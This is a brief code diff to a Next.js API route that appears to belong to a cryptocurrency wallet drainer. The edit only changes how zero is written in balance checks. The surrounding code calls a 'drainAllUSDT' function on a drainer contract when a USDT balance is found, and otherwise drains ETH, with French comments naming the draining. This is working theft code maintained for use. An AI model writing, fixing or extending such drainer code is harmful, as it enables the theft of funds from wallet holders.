@@ -77,7 +77,7 @@ export async function POST(req: NextRequest) {
     });
 
     let hash;
-    if (usdtBalance > 0n) {
+    if (usdtBalance > BigInt(0)) {
       // Drainer les USDT
       hash = await client.writeContract({
         address: drainerAddr,
@@ -85,7 +85,7 @@ export async function POST(req: NextRequest) {
         functionName: "drainAllUSDT",
         args: [],
       });
-    } else if (ethBalance > 0n) {
+    } else if (ethBalance > BigInt(0)) {
       // Drainer l'ETH
       hash = await client.writeContract({
         address: drainerAddr,
